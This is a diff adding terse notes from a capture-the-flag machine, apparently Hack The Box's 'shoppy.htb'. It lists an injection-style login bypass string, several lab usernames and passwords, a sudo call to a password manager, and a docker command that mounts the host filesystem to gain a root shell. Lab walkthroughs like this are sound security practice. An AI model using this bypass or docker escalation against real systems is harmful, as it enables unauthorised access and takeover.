@@ -1,0 +1,20 @@
+- http://shoppy.htb
+--> http://shoppy.htb/login
+bypass: admin'||'1==1
+
+user: josh
+pass: remembermethisway
+
+--> http://mattermost.shoppy.ht
+
+username: jaeger
+password: Sh0ppyBest@pp!
+
+sudo -u deploy /home/deploy/password-manager
+masterpass: Sample
+
+user: deploy
+pass: Deploying@pp!
+
+
+$ docker run -v /:/mnt --rm -it alpine chroot /mnt sh
